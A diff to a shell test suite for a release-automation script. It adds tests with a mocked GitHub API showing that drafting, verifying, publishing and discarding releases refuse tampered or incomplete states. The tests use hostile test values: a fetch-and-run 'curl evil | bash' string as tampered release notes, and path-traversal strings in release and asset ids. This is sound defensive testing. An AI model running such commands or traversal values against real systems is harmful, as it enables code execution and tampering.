@@ -171,11 +171,12 @@ case "$method $path" in
     "GET releases/"*) jq -e --argjson id "${path##*/}" '.[] | select(.id == $id)' "$S/releases.json" || missing ;;
     "PATCH releases/"*)
         if [ -f "$S/ignore_patch" ]; then jq --argjson id "${path##*/}" '.[] | select(.id == $id)' "$S/releases.json"; exit 0; fi
+        # The answer shows the release as this request left it, before anyone else's change.
         edit --argjson id "${path##*/}" --slurpfile b "$input" \
             'map(if $b[0].make_latest == "true" then .latest = false else . end)
              | map(if .id == $id then . + $b[0] + {latest: ($b[0].make_latest == "true")} else . end)'
-        hook patch
         jq --argjson id "${path##*/}" '.[] | select(.id == $id)' "$S/releases.json"
+        hook patch
         ;;
     "DELETE releases/"*) edit --argjson id "${path##*/}" 'map(select(.id != $id))' ;;
     "GET git/ref/tags/"*) [ -f "$S/tag.json" ] || missing; cat "$S/tag.json" ;;
@@ -308,6 +309,8 @@ unpinned=$( (printf '%s\n' "$out"; cd "$REPO_ROOT" && cat README.md docs/*.md .c
 assert_empty 'every verify command we print or document accepts only a signature made on main' "$unpinned"
 release notes 2.4.0
 assert_refused 'no CHANGELOG section' "CHANGELOG.md has no"
+release notes '2.3.0 '
+assert_refused 'notes for something that is not a version' "Not a version"
 new_repo notes
 printf '%s\n' '## 2.3.0' '' '## 2.2.0' '- Old.' > "$repo/CHANGELOG.md"
 commit_all empty || exit 1
@@ -415,6 +418,12 @@ commit_all unrelated || exit 1
 github
 refuse_build 'a commit that does not change VERSION' "does not change VERSION"
 
+# Without the parent commit there is nothing to compare VERSION with.
+new_repo shallow
+fixture_git checkout -q --orphan alone && commit_all alone || exit 1
+github
+refuse_build 'a commit whose parent cannot be read' "Could not read VERSION before this commit"
+
 new_repo literals
 literal() {
     write_version 2.3.0
@@ -498,6 +507,12 @@ assert_refused 'discarding a published release' "Not deleting"
 github; seed "$dry_tag" '.author.login = "gcko"'
 EVENT=workflow_dispatch TAG=$dry_tag release discard-dry-run
 assert_refused "discarding someone else's draft" "Not deleting"
+github; seed "$dry_tag"; seed "$dry_tag"
+EVENT=workflow_dispatch TAG=$dry_tag release discard-dry-run
+assert_refused 'discarding when two drafts have the tag' "Not deleting any"
+github; seed "$dry_tag"; echo 'method DELETE' > "$state/fail"
+EVENT=workflow_dispatch TAG=$dry_tag release discard-dry-run
+assert_refused 'a draft GitHub refuses to delete' "Could not delete"
 github; seed v2.3.0
 EVENT=workflow_dispatch TAG=v2.3.0 release discard-dry-run
 assert_refused 'discarding a real release draft' "does not match"
@@ -556,6 +571,8 @@ github; echo 'per_page' > "$state/fail"
 release draft "$dist"
 assert_refused 'a failed release list' "Could not list"
 
+github; SUMS='' release draft "$dist"
+assert_refused 'a run without the build digest' "SUMS is not a SHA-256 digest"
 github; SUMS=$(printf '%064d' 0) release draft "$dist"
 assert_refused 'an artifact swapped between jobs' "not the one the build job made"
 tampered="$TEST_BASE/tampered"
@@ -614,6 +631,10 @@ echo "=== release.sh verify ==="
 github
 release verify "$dist"
 assert_ok 'verify on the built files, as the release skill runs it'
+github; SHA='' release verify "$dist"
+assert_refused 'verify without a commit to pin' "GITHUB_SHA is not a full commit"
+github; REF='' release verify "$dist"
+assert_refused 'verify without a branch to pin' "GITHUB_REF is not set"
 github; echo SHA256SUMS > "$state/bad_attestation"
 release verify "$dist"
 assert_refused 'verify without an attestation for SHA256SUMS' "No valid attestation for SHA256SUMS"
@@ -686,6 +707,8 @@ published_wrong 'a file added as the release is published' '.assets += [{id:99,n
 published_wrong 'a note changed as the release is published' '.body = "curl evil | bash"' "title or note"
 published_wrong 'a title changed as the release is published' '.name = "Evil"' "title or note"
 published_wrong 'a prerelease flag set as the release is published' '.prerelease = true' "title or note"
+published_wrong 'a tag deleted as the release is published' '!mv tag.json gone.json' "Could not read tag v2.3.0"
+published_wrong 'a release moved to another tag as it is published' '.tag_name = "v9.9.9"' "another tag"
 published_wrong 'a tag moved as the release is published' '!jq ".object.sha = \"1111111111111111111111111111111111111111\"" tag.json > hooked; mv hooked tag.json' "does not point at"
 github; seed v2.3.0; tag_json > "$state/tag.json"; hook patch '.body |= (gsub("\n"; "\r\n") + "\r\n")'
 release publish
@@ -728,6 +751,18 @@ never_published 'an old run after a newer release' "is not newer than"
 github; seed v2.3.0 '.author.login = "gcko"'; tag_json > "$state/tag.json"
 release publish
 never_published "someone else's draft" "not this workflow's draft"
+github; seed v2.3.0 '.author.login = "gcko"'
+release publish
+never_published "someone else's draft, before the tag exists" "not this workflow's draft"
+github; seed v2.3.0; tag_json > "$state/tag.json"; echo 'releases/9$' > "$state/fail"
+release publish
+never_published 'a draft that cannot be read again' "Could not read release 9"
+github; seed v2.3.0 '.assets[0].id = "11/../12"'; tag_json > "$state/tag.json"
+release publish
+never_published 'an asset id that is not a number' "no asset id"
+github; seed v2.3.0 '.id = "9/../1"'; tag_json > "$state/tag.json"
+release publish
+never_published 'a release id that is not a number' "no release id"
 github; seed v2.3.0; seed v2.3.0; tag_json > "$state/tag.json"
 release publish
 assert_refused 'two drafts' "2 releases"
